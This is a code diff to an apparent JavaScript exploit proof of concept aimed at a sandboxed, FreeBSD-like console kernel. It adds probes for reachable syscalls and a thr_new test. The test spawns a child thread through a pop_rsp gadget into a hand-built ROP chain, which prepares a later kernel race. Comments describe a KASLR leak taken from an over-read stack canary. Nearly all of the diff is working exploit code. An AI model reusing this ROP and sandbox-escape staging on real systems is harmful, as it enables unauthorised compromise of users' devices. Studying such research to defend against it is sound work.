@@ -44,6 +44,10 @@ const SYS_SOCKET = 0x61;
 const SYS_NANOSLEEP = 0xf0;
 const SYS_GET_PROC_TYPE_INFO = 612; // narg=1: get_proc_type_info(buf); self, no pid
 const SYS_STAT = 0xbc; // 188: stat(path, statbuf); namei only, no driver open
+const SYS_BLOCKPOOL_OPEN = 653; // narg=1: blockpool_open(flags); flags 0 benign, no cap check
+const SYS_THR_NEW = 0x1c7; // 455: thr_new(thr_param*, size<=0x68); no cred gate
+const SYS_THR_EXIT = 0x1af; // 431: thr_exit(state*)
+const THR_MARKER = 0x5a5a; // child writes this to prove it executed
 
 // KASLR anchor. rtsock_msg_buffer pushes r15 (= &__stack_chk_guard, loaded by
 // route_output) which lands at author+0xa8 in the over-read. The guard global's
@@ -60,6 +64,8 @@ const SLOT_WRITE = 3;
 const SLOT_RECV = 5;
 const SLOT_GPTI = 6; // get_proc_type_info appended after the RTM_GET calls
 const SLOT_STAT = 7; // stat("/dev/dce") appended after get_proc_type_info
+const SLOT_BLOCKPOOL = 8; // blockpool_open(0) appended after stat
+const SLOT_THRNEW = 9; // thr_new appended after blockpool_open
 
 let leak_state = null;
 let leaked_canary = null; // set once the over-read yields a validated __stack_chk_guard
@@ -133,12 +139,54 @@ function poc_run() {
   write8(dce_path + dce_name.length, 0);
   const statbuf = malloc(0x90);
 
+  // ---- thr_new usability probe ----
+  // Spawn a child thread that pivots (start_func = pop_rsp gadget) into a stage
+  // ROP chain which writes THR_MARKER then thr_exit(0). Confirms thr_new is not
+  // nosys'd/gated AND that a spawned thread actually runs ROP without crashing
+  // the process — the prerequisite for the F6 create/destroy race. All buffers
+  // are stage-absolute (malloc returns absolute addresses), so no mmap ordering
+  // problem. Child does no TLS access; tls_base is a valid (zeroed) user buffer.
+  const t = native_context.targets;
+  const thr_marker = malloc(8);
+  write64(thr_marker, 0); // child overwrites with THR_MARKER
+  const child_rop = malloc(0x100);
+  const child_stack = malloc(0x100);
+  const child_tls = malloc(0x100);
+  for (let i = 0; i < 0x100; i += 8) write64(child_tls + i, 0);
+  const thr_param = malloc(0x68);
+  for (let i = 0; i < 0x68; i += 8) write64(thr_param + i, 0);
+
+  // child ROP: *(thr_marker)=THR_MARKER ; thr_exit(0)
+  let p = child_rop;
+  write64(p, t.pop_rdi); p += 8; write64(p, thr_marker); p += 8;
+  write64(p, t.pop_rax); p += 8; write64(p, THR_MARKER); p += 8;
+  write64(p, t.store_rax); p += 8; // *rdi = rax
+  write64(p, t.pop_rax); p += 8; write64(p, SYS_THR_EXIT); p += 8;
+  write64(p, t.pop_rdi); p += 8; write64(p, 0); p += 8; // state = NULL
+  write64(p, t.syscall_wrapper); p += 8;
+
+  // cpu_set_upcall_kse (0x80c640f0) sets tf_rsp = ((stack_base+stack_size) & ~0xf) - 8.
+  // child_stack is 16-aligned and stack_size=0xf0, so the child enters with
+  // rsp = child_stack+0xe8; start_func = pop_rsp pops [rsp] into rsp, so the
+  // &child_rop pivot pointer must sit at exactly that slot.
+  write64(child_stack + 0xe8, child_rop);
+  write64(thr_param + 0x00, t.pop_rsp); // start_func
+  write64(thr_param + 0x10, child_stack); // stack_base
+  write64(thr_param + 0x18, 0xf0); // stack_size (-> tf_rsp = child_stack+0xe8)
+  write64(thr_param + 0x20, child_tls); // tls_base
+  write64(thr_param + 0x28, 0x100); // tls_size
+
+  const thr_ts = malloc(0x10); // 30ms, let the child finish before poc_main/teardown
+  write64(thr_ts + 0, 0);
+  write64(thr_ts + 8, 30000000);
+
   leak_state = {
     backing,
     reply_off: reply - backing,
     reply_cap,
     msglen,
     gpti_off: gpti - backing,
+    thr_marker_off: thr_marker - backing,
   };
 
   // socket(PF_ROUTE, SOCK_RAW, 0) -> fd forwarded into every later call.
@@ -162,8 +210,14 @@ function poc_run() {
   const gpti_call = poc_syscall(SYS_GET_PROC_TYPE_INFO, [gpti]);
   // stat(dce_path, statbuf): untagged, both args static.
   const stat_call = poc_syscall(SYS_STAT, [dce_path, statbuf]);
+  // blockpool_open(0): narg=1, no buffer, no cap check -> benign sandbox-reach probe (F1).
+  const blockpool_call = poc_syscall(SYS_BLOCKPOOL_OPEN, [0]);
+  // thr_new(thr_param, 0x68): spawn the marker-writing child (usability probe).
+  const thr_new_call = poc_syscall(SYS_THR_NEW, [thr_param, 0x68]);
+  // nanosleep 30ms so the child runs before poc_main reads the marker / teardown.
+  const thr_nap = poc_syscall(SYS_NANOSLEEP, [thr_ts, 0]);
 
-  return [sock, opt, wr, nap, rd, gpti_call, stat_call];
+  return [sock, opt, wr, nap, rd, gpti_call, stat_call, blockpool_call, thr_new_call, thr_nap];
 }
 
 function beacon_hex(tag, bytes, off, len) {
@@ -212,6 +266,29 @@ function poc_main() {
   else dce_verdict = 'errno ' + -dce_ret;
   beacon('DCE', `stat(/dev/dce) ret=${dce_ret} -> ${dce_verdict}`);
   flush_beacons();
+
+  // blockpool_open reachability (Finding 1).
+  const bp_ret = slot(SLOT_BLOCKPOOL);
+  let bp_verdict;
+  if (bp_ret >= 0) bp_verdict = 'REACHABLE (handle ' + bp_ret + ')';
+  else if (bp_ret === -78) bp_verdict = 'ABSENT (ENOSYS: nosys in sandbox)';
+  else if (bp_ret === -1 || bp_ret === -13) bp_verdict = 'GATED (EPERM/EACCES)';
+  else bp_verdict = 'REACHABLE (errno ' + -bp_ret + ')';
+  beacon('BLOCKPOOL', `blockpool_open(0) ret=${bp_ret} -> ${bp_verdict}`);
+  flush_beacons();
+
+  // thr_new usability (prerequisite for the F6 race).
+  if (s.thr_marker_off !== undefined) {
+    const thr_ret = slot(SLOT_THRNEW);
+    const marker = stage_view.getUint32(s.thr_marker_off, true) >>> 0;
+    const ran = marker === THR_MARKER;
+    beacon(
+      'THRNEW',
+      `thr_new ret=${thr_ret} marker=0x${marker.toString(16)} child_ran=${ran ? 1 : 0}` +
+        ` -> ${thr_ret === 0 && ran ? 'USABLE (child executed ROP)' : thr_ret === 0 ? 'created but child did not run' : 'thr_new failed'}`,
+    );
+    flush_beacons();
+  }
   if (got <= 0) {
     // got<0 is -errno (e.g. -35 EAGAIN: reply not queued; -38 ENOTSUP: no PF_ROUTE).
     return;
